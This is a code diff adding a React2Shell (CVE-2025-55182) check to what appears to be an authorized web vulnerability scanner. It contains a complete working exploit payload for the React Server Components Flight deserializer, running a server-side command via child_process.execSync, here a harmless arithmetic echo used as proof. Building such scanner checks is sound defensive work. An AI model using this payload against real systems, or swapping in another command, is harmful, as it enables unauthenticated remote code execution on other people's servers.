@@ -26,7 +26,9 @@ magic prefix that can only produce an error, never an object.
 import base64
 import json
 import pickle
+import random
 import re
+import string
 import urllib.parse
 
 from .core import params_of, with_param
@@ -223,3 +225,166 @@ def deser_url(ctx, url):
                           proof=f"{kind} -> deserializer error: {err}",
                           param=name, resp=r, cwe="CWE-502")
                     return
+
+
+# ------------------------------------------------------- React2Shell (4.4)
+# React Server Components RCE — CVE-2025-55182 (CVSS 10.0, CISA KEV,
+# actively exploited since Dec 2025). The Flight protocol deserializer
+# rebuilds attacker-controlled objects without validating prototype-
+# chain references, so a crafted multipart Server Action POST walks
+# from ``__proto__`` through ``constructor.constructor`` to the global
+# Function constructor and runs JavaScript server-side — no login, no
+# valid action id, any route (Next.js reaches the vulnerable code for
+# any Next-Action header value).
+#
+# Detection follows the public scanner probe (assetnote
+# react2shell-scanner / Nuclei CVE-2025-55182 template): the payload
+# runs ONE benign shell command — ``echo $((A*B))`` with two random
+# operands — and throws a fake NEXT_REDIRECT whose digest carries the
+# output back in the ``x-action-redirect`` response header. Proof is
+# the exact pre-computed product in that header: no static string,
+# error text or reflection can produce it. The Windows variant runs
+# the same arithmetic through PowerShell and is tried only if the
+# Unix one produces no proof.
+#
+# SAFETY (why this probe is acceptable where PHP2Shell / Node2Shell
+# were rejected in the 2026-11-02 and 2026-11-09 weekly runs): those
+# checks' only reliable detection crashes the target process (PHP
+# memory exhaustion / malformed-Brotli OOB). This probe executes a
+# single read-only arithmetic echo — no file writes, no state change,
+# no allocation loop — the same proof class as the existing command-
+# injection echo markers. It runs only on authorized targets (Reconix
+# scans authorized targets only) and only after the target
+# fingerprints as Next.js, so non-RSC apps never see the payload.
+# A benign control POST (same headers, empty body) must not contain
+# the product, and a patched server answers the probe with an error
+# and no redirect header, so patched apps never flag.
+
+_RSC_BOUNDARY = "----WebKitFormBoundaryx8jO2oVc6SWP3Sad"
+_RSC_ID_ALPHABET = string.ascii_lowercase + string.digits
+
+
+def _rsc_request_id(n):
+    return "".join(random.choice(_RSC_ID_ALPHABET) for _ in range(n))
+
+
+def _rsc_flight_body(num1, num2, windows=False):
+    """Build the multipart Flight payload for CVE-2025-55182.
+
+    Three form parts, exactly as the public scanner template sends
+    them: part 0 is the forged chunk (``then`` through ``__proto__``,
+    ``resolved_model`` status, and a ``_response`` carrying the
+    JavaScript in ``_prefix`` plus the ``Function``-constructor walk
+    in ``_formData.get``); part 1 (``"$@0"``) is the self-reference
+    back to chunk 0; part 2 (``[]``) is the empty chunks array the
+    payload references as ``$Q2``. The JavaScript is built with
+    json.dumps so quoting can never break the Flight JSON."""
+    if windows:
+        cmd = 'powershell -c "%d*%d"' % (num1, num2)
+    else:
+        cmd = "echo $((%d*%d))" % (num1, num2)
+    js = ("var res=process.mainModule.require('child_process')"
+          ".execSync('%s').toString().trim();"
+          "throw Object.assign(new Error('NEXT_REDIRECT'),"
+          "{digest:`NEXT_REDIRECT;push;/login?a=${res};307;`});" % cmd)
+    part0 = {
+        "then": "$1:__proto__:then",
+        "status": "resolved_model",
+        "reason": -1,
+        "value": json.dumps({"then": "$B1337"}),
+        "_response": {
+            "_prefix": js,
+            "_formData": {"get": "$1:constructor:constructor"},
+            "_chunks": "$Q2",
+        },
+    }
+    b = _RSC_BOUNDARY
+    parts = [
+        "--%s\r\nContent-Disposition: form-data; name=\"0\"\r\n\r\n%s\r\n"
+        % (b, json.dumps(part0)),
+        "--%s\r\nContent-Disposition: form-data; name=\"1\"\r\n\r\n\"$@0\"\r\n"
+        % b,
+        "--%s\r\nContent-Disposition: form-data; name=\"2\"\r\n\r\n[]\r\n"
+        % b,
+        "--%s--\r\n" % b,
+    ]
+    return "".join(parts).encode()
+
+
+def _rsc_headers():
+    return {
+        "Next-Action": "x",
+        "X-Nextjs-Request-Id": _rsc_request_id(8),
+        "X-Nextjs-Html-Request-Id": _rsc_request_id(21),
+        "Content-Type": "multipart/form-data; boundary=" + _RSC_BOUNDARY,
+    }
+
+
+def _looks_like_nextjs(resp):
+    """Next.js fingerprint for the RSC gate: the X-Powered-By header
+    or the RSC markers in the page body. No marker, no probe."""
+    if resp is None or not resp.status:
+        return False
+    powered = (resp.header("x-powered-by") or "").lower()
+    if "next.js" in powered:
+        return True
+    body = resp.body or ""
+    return "__next_data__" in body or "_next/static" in body
+
+
+def _rsc_proof_in(resp, product):
+    """True when the response proves code execution: the
+    x-action-redirect header carries /login?a=<exact product>."""
+    if resp is None:
+        return False
+    redir = resp.header("x-action-redirect") or ""
+    m = re.search(r"/login\?a=(\d+)(?:;|$)", redir)
+    return bool(m) and int(m.group(1)) == product
+
+
+def react2shell_check(ctx, url):
+    """React2Shell (CVE-2025-55182): unauthenticated RCE in React
+    Server Components via the Flight protocol. Gated on a Next.js
+    fingerprint; proof is the exact arithmetic product returned in
+    the x-action-redirect header after the probe runs a benign
+    ``echo $((A*B))`` on the server."""
+    client, F = ctx.client, ctx.findings
+    base = client.fetch(url)
+    if not _looks_like_nextjs(base):
+        return
+    # Control: a benign POST with the same headers and an empty body
+    # must not contain the product anywhere — the number only ever
+    # appears in the probe, so its presence in a control response
+    # would mean the proof is not attributable to execution.
+    num1 = random.randint(10000, 99999)
+    num2 = random.randint(10000, 99999)
+    product = num1 * num2
+    ctrl = client.fetch(url, method="POST", headers=_rsc_headers(),
+                        raw_body=("--%s--\r\n" % _RSC_BOUNDARY).encode())
+    ctrl_text = ((ctrl.body or "") + " " +
+                 " ".join(f"{k}: {v}" for k, v in ctrl.raw_headers))
+    if str(product) in ctrl_text or str(product) in (base.body or ""):
+        return
+    for windows in (False, True):
+        body = _rsc_flight_body(num1, num2, windows=windows)
+        r = client.fetch(url, method="POST", headers=_rsc_headers(),
+                         raw_body=body)
+        if not r.status:
+            continue
+        if _rsc_proof_in(r, product):
+            variant = "PowerShell" if windows else "Unix shell"
+            F.add("Critical",
+                  "React Server Components RCE (React2Shell)", url,
+                  "This site runs React Server Components (Next.js) with "
+                  "a vulnerable Flight deserializer (CVE-2025-55182, "
+                  "CVSS 10.0). One crafted request made the server run a "
+                  "command and return its exact output in the "
+                  "x-action-redirect header — no login needed. An "
+                  "attacker can run any command on the server.",
+                  proof=f"Flight probe ran echo $(({num1}*{num2})) "
+                        f"({variant}) server-side; the exact product "
+                        f"{product} came back in the x-action-redirect "
+                        f"header",
+                  param="", resp=r, cwe="CWE-502",
+                  payload=body.decode(errors="replace"))
+            return
